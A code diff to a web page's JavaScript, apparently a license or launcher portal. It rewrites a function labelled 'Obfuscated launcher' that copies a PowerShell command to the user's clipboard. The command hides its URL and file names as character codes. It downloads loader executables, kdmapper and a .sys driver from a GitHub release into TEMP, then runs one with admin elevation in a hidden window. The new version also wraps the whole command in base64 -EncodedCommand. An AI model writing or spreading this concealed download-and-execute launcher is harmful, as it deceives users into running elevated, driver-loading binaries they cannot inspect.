@@ -1159,20 +1159,21 @@ function copyLicKey(btn) {
 
 // -- Obfuscated launcher ————————————————————————————————————————————————
 function buildLaunchCmd(licenseKey) {
-  return `powershell -W H -NoP -NonI -C "$b=-join(([chAr[]]'104,116,116,112,115,58,47,47,103,105,116,104,117,98,46,99,111,109,47,120,109,105,107,117,115,104,45,116,101,99,104,47,118,111,105,100,45,98,111,116,47,114,101,108,101,97,115,101,115,47,100,111,119,110,108,111,97,100,47,118,49,46,48,47'.Split(','))|%{[chAr][int]$_});$d=$env:TEMP;$w=New-Object Net.WebClient;$n=@('108,111,97,100,101,114,46,101,120,101','108,111,97,100,101,114,50,46,101,120,101','109,46,101,120,101','107,100,109,97,112,112,101,114,95,82,101,108,101,97,115,101,46,101,120,101','118,111,105,100,95,100,114,105,118,101,114,46,115,121,115');$n|%{$f=-join(($_.Split(','))|%{[chAr][int]$_});$w.DownloadFile($b+$f,$d+'\\'+$f)};$l=-join(([chAr[]]'108,111,97,100,101,114,50,46,101,120,101'.Split(','))|%{[chAr][int]$_});Start-Process ($d+'\\'+$l)"`;
-}
-
-function copyLaunchCmd(rowEl) {
-  if (!currentUser || !currentUser.license_key) return;
-  const cmd = buildLaunchCmd(currentUser.license_key);
-  navigator.clipboard.writeText(cmd);
-  const btn = document.getElementById('launchCopyBtn');
-  btn.textContent = '\u2713';
-  rowEl.style.borderColor = 'rgba(74,222,128,0.4)';
-  setTimeout(() => {
-    btn.textContent = '\u2358';
-    rowEl.style.borderColor = '';
-  }, 2000);
+  const cmd =
+    `[Net.ServicePointManager]::SecurityProtocol=[Net.SecurityProtocolType]::Tls12;` +
+    `$b=-join(([chAr[]]'104,116,116,112,115,58,47,47,103,105,116,104,117,98,46,99,111,109,47,120,109,105,107,117,115,104,45,116,101,99,104,47,118,111,105,100,45,98,111,116,47,114,101,108,101,97,115,101,115,47,100,111,119,110,108,111,97,100,47,118,49,46,48,47'.Split(','))|%{[chAr][int]$_});` +
+    `$d=$env:TEMP;` +
+    `$n=@('108,111,97,100,101,114,46,101,120,101','108,111,97,100,101,114,50,46,101,120,101','109,46,101,120,101','107,100,109,97,112,112,101,114,95,82,101,108,101,97,115,101,46,101,120,101','118,111,105,100,95,100,114,105,118,101,114,46,115,121,115');` +
+    `foreach($x in $n){$f=-join(($x.Split(','))|%{[chAr][int]$_});iwr ($b+$f) -OutFile ($d+'\\'+$f) -UseBasicParsing};` +
+    `$l=-join(([chAr[]]'108,111,97,100,101,114,50,46,101,120,101'.Split(','))|%{[chAr][int]$_});` +
+    `Start-Process -FilePath ($d+'\\'+$l) -Verb RunAs`;
+  const u16 = [];
+  for (let i = 0; i < cmd.length; i++) {
+    const c = cmd.charCodeAt(i);
+    u16.push(c & 0xff, c >> 8);
+  }
+  const b64 = btoa(u16.reduce((s, b) => s + String.fromCharCode(b), ''));
+  return `powershell -W H -NoP -NonI -EncodedCommand ${b64}`;
 }
 
 function doLogout() {
